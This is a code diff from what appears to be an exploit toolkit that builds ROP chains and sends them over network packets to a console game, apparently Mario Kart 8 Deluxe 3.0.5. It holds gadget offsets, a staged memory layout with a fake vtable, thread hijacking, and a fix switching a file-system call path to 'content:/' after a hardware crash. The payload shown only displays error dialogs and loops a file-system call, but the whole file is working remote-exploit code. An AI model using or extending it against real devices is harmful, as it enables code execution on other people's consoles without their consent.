@@ -24,8 +24,13 @@
  *     SleepThread sdk+0x904f8, restore-context sdk+0x39cc5c.
  *
  * The two-argument GetEntryType call is set up by restore-context:
- * x1=fsPath ("/"), x19=fsOut, x20=GetEntryType, SP/PC from the context;
- * the call gadget overwrites x0=x19 so GetEntryType(fsOut, "/") is called.
+ * x1=fsPath ("content:/"), x19=fsOut, x20=GetEntryType, SP/PC from the
+ * context; the call gadget overwrites x0=x19 so GetEntryType(fsOut,
+ * "content:/") is called.  The path MUST be mount-prefixed (`<mount>:/...`):
+ * nn::fs::detail::GetMountName aborts on a bare "/" path (C-off sdk+0x4e574
+ * -> AbortImpl), which is what caused the first hardware crash.  `content` is
+ * mounted from RomFS by main+0x60abe8 (MountRom("content", ...)).
+ *   - ShowApplicationError sdk+0x11a770, GetEntryType sdk+0x4ff30,
  *
  * Stack-direction rule: normal callees grow SP downward.  All ROP chains
  * (rop0/rop1/loopRop at the bottom of the staged region) sit BELOW the staged
@@ -100,8 +105,8 @@ export const V305_BRIDGE_SDK_OFFSETS = {
  *   [0x1fb0,0x1fc8) fake vtable (only +0x10 populated)
  *   [0x1fc8,0x1fd0) thread name "mk8dxbr\0"
  *   [0x1fd0,0x1fe8) stack meta S (S[0], S[8], S[0x10] byte)
- *   [0x1fe8,0x1ff0) NUL-terminated FS path "/"
- *   [0x1ff0,0x1ff8) DirectoryEntryType output slot
+ *   [0x1fe8,0x1ff8) NUL-terminated FS path "content:/\0" (two qwords)
+ *   [0x1ff8,0x2000) DirectoryEntryType output slot
  */
 export const V305_BRIDGE_LAYOUT = {
   rop0: 0x1040,
@@ -115,7 +120,7 @@ export const V305_BRIDGE_LAYOUT = {
   threadName: 0x1fc8,
   stackMeta: 0x1fd0,
   fsPath: 0x1fe8,
-  fsOut: 0x1ff0,
+  fsOut: 0x1ff8,
   windowSize: 0x2000
 } as const;
 
@@ -169,11 +174,11 @@ export const V305_BRIDGE_ROP_OFFSETS = {
 
 export const V305_BRIDGE_THREAD_NAME = "mk8dxbr";
 export const V305_BRIDGE_THREAD_NAME_QWORD = Buffer.from(`${V305_BRIDGE_THREAD_NAME}\0`, "ascii").readBigUInt64LE(0);
-export const V305_BRIDGE_FS_SMOKE_PATH = "/";
-export const V305_BRIDGE_FS_SMOKE_PATH_QWORD = (() => {
-  const bytes = Buffer.alloc(8);
+export const V305_BRIDGE_FS_SMOKE_PATH = "content:/";
+export const V305_BRIDGE_FS_SMOKE_PATH_QWORDS: readonly [bigint, bigint] = (() => {
+  const bytes = Buffer.alloc(16);
   bytes.write(V305_BRIDGE_FS_SMOKE_PATH, 0, "ascii");
-  return bytes.readBigUInt64LE(0);
+  return [bytes.readBigUInt64LE(0), bytes.readBigUInt64LE(8)] as const;
 })();
 export const V305_BRIDGE_PRIORITY = 0x10;
 export const V305_BRIDGE_THREAD_STACK_SIZE = 0x4000;
@@ -396,8 +401,17 @@ export function buildV305BridgePlan(
 
   const usesFs = mode === "diagnostic" || mode === "fs-loop";
   if (usesFs) {
-    // 5) Smoke-test FS path and DirectoryEntryType output slot.
-    pushWrite(V305_BRIDGE_LAYOUT.fsPath, V305_BRIDGE_FS_SMOKE_PATH_QWORD, "fsPath='/'");
+    // 5) Smoke-test FS path ("content:/", mount-prefixed) and DirectoryEntryType slot.
+    pushWrite(
+      V305_BRIDGE_LAYOUT.fsPath,
+      V305_BRIDGE_FS_SMOKE_PATH_QWORDS[0],
+      "fsPath low qword"
+    );
+    pushWrite(
+      V305_BRIDGE_LAYOUT.fsPath + 0x08,
+      V305_BRIDGE_FS_SMOKE_PATH_QWORDS[1],
+      "fsPath high qword"
+    );
     pushWrite(V305_BRIDGE_LAYOUT.fsOut, 0n, "fsOut reset");
   }
 
@@ -610,6 +624,9 @@ export async function sendV305ThreadBridgePackets(
       `callGadget=0x${plan.callGadgetAbs.toString(16)}; SleepThread=0x${plan.sleepThreadAbs.toString(16)} ` +
       `(pacing=${V305_BRIDGE_LOOP_SLEEP_NS.toString()} ns)`
   );
+  logger.debug(
+    `${stageLabel} note: fsPath must be mount-prefixed (content:/); bare "/" makes nn::fs::GetMountName abort`
+  );
 
   for (let i = 0; i < plan.writes.length; i += 1) {
     const write = plan.writes[i];
@@ -628,13 +645,15 @@ export async function sendV305ThreadBridgePackets(
     mode === "diagnostic"
       ? `Success criterion (diagnostic): the Error applet should appear TWICE with ${JSON.stringify(options.text)}. ` +
         "Applet #1 proves thread launch/context restore/ShowApplicationError from the worker. After dismissal, " +
-        "GetEntryType(\"/\") runs before applet #2; if applet #2 appears, the two-argument FS call returned normally. " +
-        "After applet #2 dismissal the worker enters the persistent GetEntryType + SleepThread loop."
+        `GetEntryType(fsOut, ${JSON.stringify(V305_BRIDGE_FS_SMOKE_PATH)}) runs before applet #2; if applet #2 appears, ` +
+        "the two-argument FS call returned normally. After applet #2 dismissal the worker enters the persistent " +
+        "GetEntryType + SleepThread loop."
       : mode === "show-only"
         ? `Success criterion (show-only): the Error applet should appear once with ${JSON.stringify(options.text)}, ` +
           "proving thread launch/context restore/ShowApplicationError; the worker then sleeps until game exit."
-        : `Success criterion (fs-loop): worker thread calls nn::fs::GetEntryType(fsOut, "/") once, then displays the ` +
-          `Error applet with ${JSON.stringify(options.text)}; after dismissal it enters the persistent GetEntryType + ` +
+        : `Success criterion (fs-loop): worker thread calls nn::fs::GetEntryType(fsOut, ` +
+          `${JSON.stringify(V305_BRIDGE_FS_SMOKE_PATH)}) once, then displays the Error applet with ` +
+          `${JSON.stringify(options.text)}; after dismissal it enters the persistent GetEntryType + ` +
           `${V305_BRIDGE_LOOP_SLEEP_NS.toString()} ns SleepThread loop (~100 Hz) while the game UI stays responsive.`;
   logger.info(
     `${stageLabel} Sent V3-B thread-launch B-1 packet from ${socketB.boundAddress()} to ` +
